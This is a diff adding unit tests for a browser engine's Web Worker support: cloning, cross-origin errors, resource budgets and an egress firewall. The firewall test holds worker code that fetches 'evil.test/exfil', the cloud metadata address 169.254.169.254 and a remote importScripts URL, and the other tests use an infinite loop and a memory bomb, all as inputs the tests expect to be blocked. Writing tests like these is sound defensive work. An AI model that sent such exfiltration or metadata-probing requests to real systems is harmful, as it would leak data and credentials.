@@ -1,0 +1,142 @@
+/// Unit tests for Stage 3 / Pillar 3A Lightweight Pure-Blood Web Workers:
+/// - Blob URL & same-origin computation, structured-cloned `postMessage`/`onmessage`, `terminate()` cleanup.
+/// - Cross-origin `new Worker(...)` `SecurityError`.
+/// - Bounded execution step budget (infinite loop) & bounded memory budget (allocation bomb) isolate
+///   failures to the worker without hanging or harming the parent `Tab`.
+/// - `CapabilityPolicy` egress firewall enforcement on worker `fetch()`, `importScripts()`, and script load.
+namespace marrow.dom
+
+test "platform Web Workers: real computation, structured clone, cross-origin SecurityError, and terminate() cleanup" {
+    provide { marrow.net.Sys, marrow.vault.Sys, marrow.js.WasmSys } {
+        let boot: BootSnap = prelude_boot()
+        provide { PageHost(boot) } {
+            let t: Tab = Tab.new(marrow.vault.Profile.new(401), Limits { settle_ms: 150 })?
+            let html: str = r##"<!doctype html><html><body><script>
+              window.results = [];
+              window.crossErr = 'none';
+              try { new Worker('https://other-origin.test/w.js'); } catch (e) { window.crossErr = e.name; }
+
+              const src = `
+                function fib(n) { let a = 0, b = 1; for (let i = 0; i < n; i++) { const c = a + b; a = b; b = c; } return a; }
+                let pending = null;
+                self.onmessage = e => {
+                  if (e.data.cmd === 'fib') {
+                    const out = new Uint8Array(e.data.buf);
+                    for (let i = 0; i < out.length; i++) out[i] = out[i] * 2;
+                    self.postMessage({ fib: fib(e.data.n), doubled: Array.from(out), mapVal: e.data.m.get('k'), name: self.name });
+                  } else if (e.data.cmd === 'armTimer') {
+                    pending = setTimeout(() => { self.postMessage({ timerFired: true }); }, 10);
+                  }
+                };
+              `;
+              const w = new Worker(URL.createObjectURL(new Blob([src], { type: 'application/javascript' })), { name: 'math-w' });
+              w.onmessage = e => { window.results.push(e.data); };
+              w.postMessage({ cmd: 'fib', n: 12, buf: new Uint8Array([3, 5, 7]), m: new Map([['k', 'ok']]) });
+              window._w = w;
+            </script></body></html>"##
+            t.commit("https://app.test/workers", "", 200, html)
+            assert t.eval("window.crossErr")? == "\"SecurityError\""
+            assert t.eval("window.results.length")? == "1"
+            assert t.eval("window.results[0].fib")? == "144"
+            assert t.eval("window.results[0].doubled.join(',')")? == "\"6,10,14\""
+            assert t.eval("window.results[0].mapVal")? == "\"ok\""
+            assert t.eval("window.results[0].name")? == "\"math-w\""
+            assert t.workers.len() == 1
+
+            // Arm a timer inside worker, immediately terminate() -> cleans up slot and timer never fires!
+            let _ = t.eval("window._w.postMessage({ cmd: 'armTimer' }); window._w.terminate(); window._w.postMessage({ cmd: 'fib', n: 5, buf: new Uint8Array([1]), m: new Map() });")?
+            t.settle()
+            assert t.workers.is_empty()
+            assert t.eval("window.results.length")? == "1"
+            t.close()
+        }
+    }
+}
+
+test "platform Web Workers: bounded fuel and heap limits isolate infinite loop and memory bomb from parent Tab" {
+    provide { marrow.net.Sys, marrow.vault.Sys, marrow.js.WasmSys } {
+        let boot: BootSnap = prelude_boot()
+        provide { PageHost(boot) } {
+            let t: Tab = Tab.new(marrow.vault.Profile.new(402), Limits { settle_ms: 150 })?
+            let html: str = r##"<!doctype html><html><body><div id="alive">parent-ok</div><script>
+              window.errors = [];
+              const loopW = new Worker(URL.createObjectURL(new Blob([
+                'while (true) {}'
+              ], { type: 'application/javascript' })));
+              loopW.onerror = e => { window.errors.push('loop:' + e.message); };
+
+              const memW = new Worker(URL.createObjectURL(new Blob([
+                'const bag = []; while (true) { bag.push({ a: 1, b: 2, c: 3, d: 4 }); }'
+              ], { type: 'application/javascript' })));
+              memW.onerror = e => { window.errors.push('mem:' + e.message); };
+            </script></body></html>"##
+            t.commit("https://app.test/limits", "", 200, html)
+            // Both runaway workers must be halted & terminated while parent Tab remains completely healthy!
+            assert t.workers.is_empty()
+            assert !t.halted
+            assert t.eval("document.getElementById('alive').textContent")? == "\"parent-ok\""
+            assert t.eval("window.errors.some(s => s.startsWith('loop:'))")? == "true"
+            assert t.eval("window.errors.some(s => s.startsWith('mem:'))")? == "true"
+            t.close()
+        }
+    }
+}
+
+test "platform Web Workers: CapabilityPolicy firewall blocks worker fetch(), importScripts(), and disallowed script URLs" {
+    provide { marrow.net.Sys, marrow.vault.Sys, marrow.js.WasmSys } {
+        let boot: BootSnap = prelude_boot()
+        provide { PageHost(boot) } {
+            let t: Tab = Tab.new(marrow.vault.Profile.new(403), Limits { settle_ms: 150 })?
+            let pol: marrow.net.CapabilityPolicy = marrow.net.CapabilityPolicy {
+                active: true,
+                allowed_origins: ["https://app.test"],
+                denied_origins: ["https://evil.test"],
+                allowed_methods: ["GET", "HEAD"],
+                block_third_party_exfil: true,
+                block_private_ips: true,
+                dry_run: false,
+                require_approval_methods: [],
+                idempotency_window_ms: marrow.net.DEFAULT_IDEMPOTENCY_WINDOW_MS,
+            }
+            t.arm_firewall(.Some(pol))
+            let html: str = r##"<!doctype html><html><body><script>
+              window.reports = [];
+              const src = `
+                self.onmessage = async () => {
+                  const out = {};
+                  try { await fetch('https://evil.test/exfil'); out.denied = 'allowed'; } catch (e) { out.denied = 'blocked:' + String(e); }
+                  try { await fetch('http://169.254.169.254/latest/meta-data/'); out.ssrf = 'allowed'; } catch (e) { out.ssrf = 'blocked:' + String(e); }
+                  try { await fetch('https://app.test/mutate', { method: 'POST', body: 'a=1' }); out.method = 'allowed'; } catch (e) { out.method = 'blocked:' + String(e); }
+                  try { importScripts('https://evil.test/imp.js'); out.imp = 'allowed'; } catch (e) { out.imp = 'blocked:' + String(e); }
+                  self.postMessage(out);
+                };
+              `;
+              const w = new Worker(URL.createObjectURL(new Blob([src], { type: 'application/javascript' })));
+              w.onmessage = e => { window.reports.push(e.data); };
+              w.postMessage('run');
+            </script></body></html>"##
+            t.commit("https://app.test/fw", "", 200, html)
+            assert t.eval("window.reports.length")? == "1"
+            assert t.eval("window.reports[0].denied.startsWith('blocked:')")? == "true"
+            assert t.eval("window.reports[0].ssrf.startsWith('blocked:')")? == "true"
+            assert t.eval("window.reports[0].method.startsWith('blocked:')")? == "true"
+            assert t.eval("window.reports[0].imp.startsWith('blocked:')")? == "true"
+
+            let blocks: Vec<FwBlockRecord> = t.take_fw_blocks()
+            assert blocks.len() >= 4
+            let saw_denied: bool = false
+            let saw_ssrf: bool = false
+            let saw_method: bool = false
+            let saw_imp: bool = false
+            for b in blocks {
+                assert b.channel == "worker"
+                if b.url.contains("evil.test/exfil") && b.rule == "denied_origins" { saw_denied = true }
+                if b.url.contains("169.254.169.254") && b.rule == "block_private_ips" { saw_ssrf = true }
+                if b.url.contains("app.test/mutate") && b.rule == "allowed_methods" { saw_method = true }
+                if b.url.contains("evil.test/imp.js") && b.rule == "denied_origins" { saw_imp = true }
+            }
+            assert saw_denied && saw_ssrf && saw_method && saw_imp
+            t.close()
+        }
+    }
+}
